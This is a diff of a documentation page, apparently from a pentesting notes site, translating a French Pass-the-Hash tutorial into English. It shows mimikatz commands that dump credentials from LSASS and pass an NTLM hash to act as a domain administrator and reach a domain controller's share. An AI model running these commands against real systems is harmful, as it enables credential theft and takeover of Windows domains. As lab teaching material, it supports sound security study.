@@ -1,12 +1,32 @@
 ---
-icon: key
+description: >-
+  Active Directory security notes for Pass-the-Hash on Windows, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
+icon: right-left
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Pass-the-Hash sous Windows
+# Pass-the-Hash on Windows
 
-Si une machine se connecte à un partage SMB avec une IP au lieu du nom d’hôte, l’authentification passe souvent par NTLM.
+If a machine connects to an SMB share with an IP instead of the hostname, authentication often goes through NTLM.
 
-Exemple :
+Example:
 
 ```powershell
 dir \\172.16.0.10\c$
@@ -15,12 +35,12 @@ dir \\172.16.0.10\c$
 <figure><img src="../../.gitbook/assets/image (3309).png" alt="" width="563"><figcaption></figcaption></figure>
 
 {% hint style="info" %}
-Le NTLM (NT LAN Manager) est une suite de protocoles de sécurité développée par Microsoft. Il permet principalement d’authentifier les utilisateurs sur un réseau informatique, c’est-à-dire de vérifier leur identité lorsqu’ils tentent d’accéder à un ordinateur, un serveur ou un dossier partagé. NTLM fonctionne en échangeant des informations chiffrées entre l’utilisateur et le serveur afin d’éviter l’envoi direct du mot de passe sur le réseau. Bien qu’il ait longtemps été utilisé dans les environnements Windows, ce protocole est aujourd’hui progressivement remplacé par Kerberos, considéré comme plus sécurisé et plus performant.
+NTLM (NT LAN Manager) is a suite of security protocols developed by Microsoft. It mainly allows users to be authenticated on a computer network, that is to say, to verify their identity when they try to access a computer, a server or a shared folder. NTLM works by exchanging encrypted information between the user and the server to avoid sending the password directly over the network. Although it has long been used in Windows environments, this protocol is now gradually being replaced by Kerberos, considered more secure and more efficient.
 {% endhint %}
 
-Depuis `WS01`, nous voyons que l’accès dépend du contexte déjà chargé en mémoire.
+From `WS01`, we see that access depends on the context already loaded in memory.
 
-Ici, aucune nouvelle authentification n’est demandée, car le processus réutilise les secrets déjà présents dans `LSASS`.
+Here, no new authentication is requested, because the process reuses the secrets already present in `LSASS`.
 
 ```bash
  dir \\172.16.0.10\c$
@@ -28,7 +48,7 @@ Ici, aucune nouvelle authentification n’est demandée, car le processus réuti
 
 <figure><img src="../../.gitbook/assets/image (27).png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons ensuite injecter le hash NTLM d’un autre compte, par exemple `administrador`.
+We can then inject the NTLM hash of another account, for example `administrador`.
 
 ```bash
 .\mimikatz.exe
@@ -38,15 +58,15 @@ sekurlsa::logonpasswords
 
 <figure><img src="../../.gitbook/assets/image (28).png" alt=""><figcaption></figcaption></figure>
 
-Avec `mimikatz`, nous lançons un Pass-the-Hash.
+With `mimikatz`, we are launching a Pass-the-Hash.
 
 ```bash
 sekurlsa::pth /user:administrador /domain:whoami.local /ntlm:a87f3a337d73085c45f9416be5787d86
 ```
 
-Une nouvelle console s’ouvre dans le contexte de ce compte.
+A new console opens in the context of this account.
 
-Nous pouvons alors accéder aux ressources du contrôleur de domaine avec cette identité.
+We can then access the domain controller's resources with this identity.
 
 ```powershell
 dir \\172.16.0.100\c$
